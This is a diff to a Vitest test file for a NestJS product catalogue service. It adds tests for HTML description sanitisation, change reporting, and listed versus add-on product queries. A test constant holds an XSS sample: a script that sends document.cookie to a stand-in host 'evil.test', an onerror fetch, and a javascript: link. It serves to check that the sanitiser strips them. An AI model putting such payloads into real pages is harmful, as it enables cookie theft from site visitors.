@@ -1,6 +1,7 @@
 import "reflect-metadata";
 import { Test } from "@nestjs/testing";
 import { beforeEach, describe, expect, it, vi } from "vitest";
+import { z } from "zod";
 import type { CreateProduct } from "@nexum/contracts";
 import { ProductsService } from "./products.service";
 import type { AddMedia } from "./dto/catalog.dto";
@@ -27,6 +28,8 @@ const FOREIGN_VARIANT_ID = "eeeeeeee-eeee-4eee-8eee-eeeeeeeeeeee";
  */
 interface Recorded {
   outbox: { topic: string; payload: Record<string, unknown> }[];
+  productCreates: Record<string, unknown>[];
+  translationUpserts: Record<string, unknown>[];
   priceHistory: Record<string, unknown>[];
   ledger: Record<string, unknown>[];
   variantCreates: Record<string, unknown>[];
@@ -40,7 +43,10 @@ interface Recorded {
 function buildTx(recorded: Recorded, overrides: Record<string, unknown> = {}) {
   return {
     product: {
-      create: vi.fn(async () => ({ id: PRODUCT_ID, slug: "creatina" })),
+      create: vi.fn(async (args: { data: Record<string, unknown> }) => {
+        recorded.productCreates.push(args.data);
+        return { id: PRODUCT_ID, slug: "creatina" };
+      }),
       update: vi.fn(async (args: { data: Record<string, unknown> }) => {
         recorded.productUpdates.push(args.data);
         return { id: PRODUCT_ID };
@@ -57,7 +63,12 @@ function buildTx(recorded: Recorded, overrides: Record<string, unknown> = {}) {
         return { count: 1 };
       }),
     },
-    productTranslation: { upsert: vi.fn(async () => ({})) },
+    productTranslation: {
+      upsert: vi.fn(async (args: Record<string, unknown>) => {
+        recorded.translationUpserts.push(args);
+        return {};
+      }),
+    },
     productCategory: {
       deleteMany: vi.fn(async () => ({ count: 0 })),
       createMany: vi.fn(async () => ({ count: 0 })),
@@ -105,6 +116,8 @@ function buildTx(recorded: Recorded, overrides: Record<string, unknown> = {}) {
 function emptyRecorded(): Recorded {
   return {
     outbox: [],
+    productCreates: [],
+    translationUpserts: [],
     priceHistory: [],
     ledger: [],
     variantCreates: [],
@@ -189,6 +202,7 @@ function createInput(overrides: Partial<CreateProduct> = {}): CreateProduct {
     ],
     categoryIds: [],
     restrictedCountries: [],
+    listed: true,
     ...overrides,
   };
 }
@@ -1047,3 +1061,362 @@ describe("ProductsService.removeMedia", () => {
     expect(harness.recorded.outbox).toEqual([]);
   });
 });
+
+// ---------------------------------------------------------------------------
+// Description sanitisation, and reporting that it happened
+// ---------------------------------------------------------------------------
+
+/**
+ * The recorded Prisma payloads are parsed, never cast.
+ *
+ * The same rule the service applies to raw query rows applies to a test reading
+ * back what the service wrote: a `as { description: string }` would keep passing
+ * after the write shape changed underneath it.
+ */
+const createdTranslationsSchema = z.object({
+  translations: z.object({
+    create: z.array(z.object({ locale: z.string(), description: z.string() })),
+  }),
+});
+
+const translationUpsertSchema = z.object({
+  create: z.object({ locale: z.string(), description: z.string() }),
+  update: z.object({ description: z.string() }),
+});
+
+/** Everything an admin could paste that must not survive into the column. */
+const HOSTILE_DESCRIPTION =
+  '<p>Creatina <strong>pura</strong></p>' +
+  '<script>fetch("https://evil.test?c="+document.cookie)</script>' +
+  '<img src=x onerror="fetch(\'https://evil.test\')">' +
+  '<a href="javascript:alert(1)">oferta</a>';
+
+function addOnHydratedProduct() {
+  return {
+    id: PRODUCT_ID,
+    slug: "shaker",
+    status: "ACTIVE" as const,
+    taxClass: "STANDARD" as const,
+    restrictedCountries: [],
+    listed: false,
+    createdAt: new Date("2026-03-01T00:00:00.000Z"),
+    updatedAt: new Date("2026-03-01T00:00:00.000Z"),
+    deletedAt: null,
+    translations: [],
+    media: [],
+    categories: [],
+    variants: [
+      {
+        id: VARIANT_ID,
+        productId: PRODUCT_ID,
+        sku: "NX-SHAKER",
+        name: null,
+        options: {},
+        currency: "EUR",
+        priceNet: 826,
+        priceTax: 173,
+        priceGross: 999,
+        compareAtGross: null,
+        taxRateBps: 2100,
+        weightGrams: 120,
+        isActive: true,
+        version: 0,
+        inventory: null,
+        image: null,
+        batches: [],
+      },
+    ],
+  };
+}
+
+describe("ProductsService — description sanitisation on write", () => {
+  async function harnessReadingBack(): Promise<Harness> {
+    return buildHarness({
+      product: { findUnique: vi.fn(async () => addOnHydratedProduct()) },
+    });
+  }
+
+  /**
+   * THE STORED COPY IS THE AUTHORITATIVE ONE.
+   *
+   * The storefront sanitises again at render, and that is defence in depth
+   * rather than the primary control: rows written before this existed, and rows
+   * written by a future consumer of the same column, only inherit the guarantee
+   * if the column itself is clean.
+   */
+  it("stores a description stripped of script, event handlers and javascript: hrefs", async () => {
+    const harness = await harnessReadingBack();
+
+    await harness.service.create(
+      createInput({
+        translations: [
+          {
+            locale: "es",
+            name: "Creatina",
+            shortDescription: "corta",
+            description: HOSTILE_DESCRIPTION,
+          },
+        ],
+      }),
+      ACTOR_ID,
+    );
+
+    const data = createdTranslationsSchema.parse(harness.recorded.productCreates[0]);
+    const stored = data.translations.create[0]?.description ?? "";
+
+    expect(stored).not.toContain("<script");
+    // The CONTENTS go too, not just the tag — otherwise the payload survives as
+    // visible text and a second consumer that renders it unescaped is exploited.
+    expect(stored).not.toContain("document.cookie");
+    expect(stored).not.toContain("onerror");
+    expect(stored).not.toContain("javascript:");
+    expect(stored).not.toContain("<img");
+    // The legitimate markup an admin actually wrote is untouched.
+    expect(stored).toContain("<strong>pura</strong>");
+  });
+
+  it("names the locales it rewrote, so the change is not silent", async () => {
+    const harness = await harnessReadingBack();
+
+    const result = await harness.service.create(
+      createInput({
+        translations: [
+          {
+            locale: "es",
+            name: "Creatina",
+            shortDescription: "corta",
+            description: HOSTILE_DESCRIPTION,
+          },
+          {
+            locale: "en",
+            name: "Creatine",
+            shortDescription: "short",
+            description: "<p>Nothing to remove</p>",
+          },
+        ],
+      }),
+      ACTOR_ID,
+    );
+
+    // Only the locale that actually changed. Reporting both would send an admin
+    // hunting through copy the sanitiser never touched.
+    expect(result.sanitizedLocales).toEqual(["es"]);
+  });
+
+  it("reports nothing when the submitted description was already safe", async () => {
+    const harness = await harnessReadingBack();
+
+    const result = await harness.service.create(
+      createInput({
+        translations: [
+          {
+            locale: "es",
+            name: "Creatina",
+            shortDescription: "corta",
+            description: "<p>Creatina monohidratada</p>",
+          },
+        ],
+      }),
+      ACTOR_ID,
+    );
+
+    // Absence is the signal the controller relies on: no locales, no header.
+    expect(result.sanitizedLocales).toEqual([]);
+  });
+
+  it("sanitises on update too, not only on create", async () => {
+    const harness = await harnessReadingBack();
+
+    const result = await harness.service.update(PRODUCT_ID, {
+      translations: [
+        {
+          locale: "es",
+          name: "Creatina",
+          shortDescription: "corta",
+          description: HOSTILE_DESCRIPTION,
+        },
+      ],
+    });
+
+    const upsert = translationUpsertSchema.parse(harness.recorded.translationUpserts[0]);
+
+    expect(upsert.create.description).not.toContain("<script");
+    // BOTH branches of the upsert. Sanitising only `create` leaves every EDIT of
+    // an existing translation unguarded, which is the common path.
+    expect(upsert.update.description).not.toContain("<script");
+    expect(result.sanitizedLocales).toEqual(["es"]);
+  });
+
+  /**
+   * `shortDescription` renders as plain text, so escaping it would turn an
+   * admin's literal "10 < 20" into a visible "10 &lt; 20". Escaping is right for
+   * `description` for exactly the reason it is wrong here.
+   */
+  it("leaves shortDescription byte-identical", async () => {
+    const harness = await harnessReadingBack();
+
+    await harness.service.create(
+      createInput({
+        translations: [
+          {
+            locale: "es",
+            name: "Creatina",
+            shortDescription: "10 < 20 & 5 > 1",
+            description: "<p>ok</p>",
+          },
+        ],
+      }),
+      ACTOR_ID,
+    );
+
+    const data = z
+      .object({
+        translations: z.object({
+          create: z.array(z.object({ shortDescription: z.string() })),
+        }),
+      })
+      .parse(harness.recorded.productCreates[0]);
+
+    expect(data.translations.create[0]?.shortDescription).toBe("10 < 20 & 5 > 1");
+  });
+});
+
+// ---------------------------------------------------------------------------
+// LISTED vs ADD-ON
+// ---------------------------------------------------------------------------
+
+/** The bound statement the service handed to Postgres. Parsed, not cast. */
+const boundQuerySchema = z.object({ sql: z.string(), values: z.array(z.unknown()) });
+
+async function harnessCapturingSql(): Promise<{
+  harness: Harness;
+  queryRaw: ReturnType<typeof spyQueryRaw>;
+}> {
+  const queryRaw = spyQueryRaw();
+  const harness = await buildHarness({ $queryRaw: queryRaw });
+  return { harness, queryRaw };
+}
+
+/**
+ * Typed through `vi.fn`'s generic rather than through a declared parameter: the
+ * recorded call has to be `unknown` (a no-argument implementation records
+ * `never`, and `calls[0]?.[0]` then cannot be parsed), and a parameter written
+ * only to carry that type is an unused binding this repo lints as an error.
+ */
+function spyQueryRaw() {
+  return vi.fn<(statement: unknown) => Promise<{ id: string }[]>>(async () => []);
+}
+
+describe("ProductsService.listPublic — the add-on exclusion", () => {
+  it("asks Postgres for listed products only", async () => {
+    const { harness, queryRaw } = await harnessCapturingSql();
+
+    await harness.service.listPublic({ sort: "newest", limit: 24 }, "es");
+
+    const statement = boundQuerySchema.parse(queryRaw.mock.calls[0]?.[0]);
+
+    expect(statement.sql).toContain("p.listed =");
+    expect(statement.values).toContain(true);
+    expect(statement.values).not.toContain(false);
+  });
+
+  /**
+   * The narrowing is not a parameter, and this is the test that says so.
+   *
+   * `ProductListQuery` has no member that reaches the visibility filter, so
+   * there is nothing to pass; if one is ever added, this assertion is where the
+   * consequence shows up rather than in production.
+   */
+  it("pins the audience regardless of what the caller sent", async () => {
+    const { harness, queryRaw } = await harnessCapturingSql();
+
+    await harness.service.listPublic(
+      { sort: "price_asc", limit: 5, search: "shaker", category: "accesorios" },
+      "en",
+    );
+
+    const statement = boundQuerySchema.parse(queryRaw.mock.calls[0]?.[0]);
+
+    expect(statement.values).toContain(true);
+    expect(statement.values).toContain("ACTIVE");
+  });
+});
+
+describe("ProductsService.listPublicAddOns", () => {
+  it("returns add-ons and nothing else", async () => {
+    const { harness, queryRaw } = await harnessCapturingSql();
+
+    await harness.service.listPublicAddOns({ locale: "es", limit: 12 }, "es");
+
+    const statement = boundQuerySchema.parse(queryRaw.mock.calls[0]?.[0]);
+
+    expect(statement.sql).toContain("p.listed =");
+    expect(statement.values).toContain(false);
+    // It is not a back door to drafts or deleted rows either: an add-on gets
+    // exactly the protections an ordinary public listing gets.
+    expect(statement.values).toContain("ACTIVE");
+    expect(statement.sql).toContain('p."deletedAt" IS NULL');
+    expect(statement.sql).toContain('v2."isActive" = TRUE');
+  });
+
+  it("orders by name rather than by recency, so the strip does not reshuffle", async () => {
+    const { harness, queryRaw } = await harnessCapturingSql();
+
+    await harness.service.listPublicAddOns({ locale: "es", limit: 12 }, "es");
+
+    const statement = boundQuerySchema.parse(queryRaw.mock.calls[0]?.[0]);
+
+    expect(statement.sql).toContain("ORDER BY candidate.sort_name ASC");
+  });
+
+  it("serves the narrow PublicProduct shape, never the wide one", async () => {
+    const harness = await buildHarness({
+      $queryRaw: vi.fn(async () => [{ id: PRODUCT_ID }]),
+      product: { findMany: vi.fn(async () => [addOnHydratedProduct()]) },
+    });
+
+    const page = await harness.service.listPublicAddOns({ locale: "es", limit: 12 }, "es");
+    const [item] = page.items;
+
+    expect(item?.slug).toBe("shaker");
+    // `onHand`, `reserved` and `lowStockThreshold` are stock intelligence and
+    // are absent from the public inventory record.
+    expect(item?.variants[0]?.inventory).not.toHaveProperty("onHand");
+  });
+});
+
+describe("ProductsService.getBySlugPublic — add-ons stay reachable", () => {
+  /**
+   * UNLISTED IS NOT HIDDEN. The whole point of an add-on is that a product page
+   * links to it; 404ing the destination would make the feature unusable, and
+   * `getBySlugPublic` therefore filters on status and never on `listed`.
+   */
+  it("serves an add-on by slug", async () => {
+    const harness = await buildHarness({
+      product: { findFirst: vi.fn(async () => addOnHydratedProduct()) },
+    });
+
+    const product = await harness.service.getBySlugPublic("shaker");
+
+    expect(product.slug).toBe("shaker");
+    expect(product.listed).toBe(false);
+  });
+
+  it("reads the row without consulting the listed column at all", async () => {
+    // Same reason as `spyQueryRaw`: the generic types the recorded argument as
+    // `unknown` without declaring a parameter nothing reads.
+    const findFirst = vi.fn<(args: unknown) => Promise<ReturnType<typeof addOnHydratedProduct>>>(
+      async () => addOnHydratedProduct(),
+    );
+    const harness = await buildHarness({ product: { findFirst } });
+
+    await harness.service.getBySlugPublic("shaker");
+
+    const args = z
+      .object({ where: z.record(z.unknown()) })
+      .parse(findFirst.mock.calls[0]?.[0]);
+
+    expect(Object.keys(args.where)).not.toContain("listed");
+  });
+});
+
